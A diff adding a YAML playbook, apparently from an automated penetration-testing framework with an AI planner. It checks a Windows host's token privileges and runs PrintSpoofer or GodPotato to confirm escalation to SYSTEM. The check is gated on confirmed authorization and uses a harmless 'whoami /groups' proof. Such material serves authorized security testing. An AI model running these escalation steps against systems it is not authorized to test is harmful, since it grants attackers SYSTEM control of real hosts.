@@ -1,0 +1,60 @@
+id: win-token-abuse
+match:
+  goal_type: [exploit, post]
+  asset_type: [host, ip, service]
+  prior_state:
+    - target-authorization-confirmed
+    - os-windows
+notes: "PrintSpoofer/GodPotato token-abuse check on authorized {host}. It reads the current token privileges and, only when the uploaded C:/Windows/Temp/forge/PrintSpoofer64.exe ({printspoofer_path}) or GodPotato-NET4.exe ({godpotato_path}) is present, runs it once with a non-interactive `whoami /groups` payload to prove whether SeImpersonate yields SYSTEM. No payload is downloaded or bundled, and no persistent shell is started."
+vars:
+  - printspoofer_path
+  - godpotato_path
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        ps="$(command -v powershell.exe 2>/dev/null || command -v powershell 2>/dev/null)"
+        [ -n "$ps" ] || { echo "powershell=absent"; exit 4; }
+        "$ps" -NoProfile -NonInteractive -Command '
+        $priv = (whoami /priv) -join "`n"
+        foreach ($name in "SeImpersonatePrivilege","SeAssignPrimaryTokenPrivilege") {
+          if ($priv -match ($name + "\s+.*Enabled")) { Write-Output ("token_privilege=" + $name + " enabled") }
+        }
+        '
+        for f in "{printspoofer_path}" "{godpotato_path}"; do
+          if [ -f "$f" ]; then echo "payload_present path=$f"; else echo "payload_absent path=$f"; fi
+        done
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: false
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        sp="{printspoofer_path}"
+        gp="{godpotato_path}"
+        if [ -f "$sp" ]; then
+          out="$("$sp" -i -c "cmd /c whoami /groups" 2>&1)"
+        elif [ -f "$gp" ]; then
+          out="$("$gp" -cmd "cmd /c whoami /groups" 2>&1)"
+        else
+          echo "token_abuse=payload_absent"
+          exit 0
+        fi
+        printf '%s\n' "$out" | head -c 2000
+        if printf '%s' "$out" | grep -qE 'S-1-16-16384|NT AUTHORITY[\\]SYSTEM'; then
+          echo "token_abuse=confirmed"
+        else
+          echo "token_abuse=unconfirmed"
+        fi
+    needs_llm: false
+    timeout_seconds: 120
+    continue_on_error: true
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'If token_abuse=confirmed, record a high-severity local privilege-escalation finding for {host} with the observed SYSTEM group list as evidence and schedule the smallest follow-up that needs the elevated context. If payload_absent, schedule the operator-approved upload of PrintSpoofer or GodPotato; never download it.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
